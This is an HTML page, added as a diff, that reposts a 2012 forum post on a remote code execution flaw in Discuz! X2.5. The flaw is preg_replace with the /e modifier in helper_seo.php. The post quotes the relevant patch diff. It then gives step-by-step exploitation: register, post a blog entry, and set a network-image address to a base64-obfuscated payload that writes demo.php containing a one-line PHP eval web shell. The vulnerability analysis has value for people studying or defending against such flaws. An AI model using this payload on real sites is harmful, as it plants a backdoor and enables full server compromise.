@@ -1,0 +1,161 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>补发20120407 Discuz! X2.5 远程代码执行漏洞及EXP[XDAY]</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>补发20120407 Discuz! X2.5 远程代码执行漏洞及EXP[XDAY]</h1>
+
+<div class="meta">
+
+作者：godblack
+
+<br>
+
+发布时间：2012-10-09 21:57:49
+
+<br>
+
+浏览：5866
+
+&nbsp;&nbsp;
+
+评论：23
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">补发20120407 Discuz! X2.5 远程代码执行漏洞及EXP[XDAY]</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-10-09 21:57:49</span>
+<span class="meta_comments"><a href="articles-20903.html#comments">23</a></span>
+                        <span class="meta_author"><a href="members-profile-4976.html" title="godblack" rel="author" class="article-meta-data"><i class="fa fa-user"></i>godblack</a></span>
+                        <span class="meta_eyes">5866</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">最近大家开始关注discuz了，由于之前t00ls关站好久，错过一些dz的漏洞，转载下。<div id="code0"><pre><code class="php">if(!defined('IN_DISCUZ')) {<br>
+@@ -89,7 +89,7 @@}<br>
+}<br>
+if($searcharray &amp;&amp; $replacearray) {<br>
+- $content = preg_replace("/(.*?)|()|(\[attach\](\d+)\[\/attach\])/ies", 'helper_seo::base64_transform("encode", "", "\\1\\2\\3", "")', $content);<br>
++ $content = preg_replace("/(.*?)|()|(\[attach\](\d+)\[\/attach\])/ies", "helper_seo::base64_transform('encode', '', '\\1\\2\\3', '')", $content);<br>
+$content = preg_replace($searcharray, $replacearray, $content, 1);<br>
+$content = preg_replace("/(.*?)/ies", "helper_seo::base64_transform('decode', '', '\\1', '')", $content);<br>
+}<br>
+@@ -100,7 +100,7 @@<br>
+<br>
+public static function base64_transform($type, $prefix, $string, $suffix) {<br>
+&nbsp; &nbsp; if($type == 'encode') {<br>
+-&nbsp; &nbsp;&nbsp; &nbsp;return $prefix.base64_encode(str_replace("\'", "'", $string)).$suffix;&nbsp; &nbsp; // - -<br>
++&nbsp; &nbsp;&nbsp; &nbsp;return $prefix.base64_encode(str_replace("\\\"", "\"", $string)).$suffix;<br>
+} elseif($type == 'decode') {<br>
+&nbsp; &nbsp;&nbsp; &nbsp; return $prefix.base64_decode($string).$suffix;<br>
+}</code></pre></div>够清楚吧，问题在/source/class/helper/helper_seo.php 92行附近的：<div id="code1"><pre><code class="php"> $content = preg_replace("/(.*?)|()|(\[attach\](\d+)\[\/attach\])/ies", 'helper_seo::base64_transform("encode", "", "\\1\\2\\3", "")', $content); </code></pre></div>preg_replace 使用了e修正符，又是双引号，所以导致远程任意代码执行。<br>
+<br>
+需要论坛支持个功能，啥功能看68行 $_G['cache']['relatedlink']，grep下relatedlink一路跟，具体代码先不贴，找到需要后台开个seo功能，在运营-关联链接 /admin.php?frames=yes&amp;action=misc&amp;operation=relatedlink，且至少需要设置一个链接，这功能不是所有管理员都开，但是我觉得大部分都会开，如果不开，它就只能是个后台拿shell的tips了。<br>
+ function_core.php 1925<div id="code2"><pre><code class="php">function parse_related_link($content, $extent) {<br>
+return helper_seo::parse_related_link($content, $extent);<br>
+} </code></pre></div>看正则<div id="code3"><pre><code class="php"> "/(.*?)|()|(\[attach\](\d+)\[\/attach\])/ies" </code></pre></div><strong>利用方式：</strong> <br>
+<br>
+1.注册任意账户<br>
+2.登陆用户，发表blog日志（注意是日志）<br>
+3.添加图片，选择网络图片，地址{${fputs(fopen(base64_decode(ZGVtby5waHA),w),base64_decode(PD9waHAgQGV2YWwoJF9QT1NUW2NdKTsgPz5vaw))}}<br>
+4.访问日志，论坛根目录下生成demo.php，一句发密码c</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/49/76_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4976.html"><span class="gif_csc" style="color: #9400D3; text-shadow: 2px 2px 5px #9400D3; font-weight: 800;">godblack</span></a><span class="posts">494篇文章</span><span class="posts">1209篇回复</span><span class="verify"><img src="/images/certification.png" alt="T00ls认证专家。" title="T00ls认证专家。"></span>
+        <p><span class="vcard author"><span class="fn">一个高尚的人，一个纯粹的人，一个有道德的人，一个脱离了低级趣味的人，一个有益于人民的人。</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
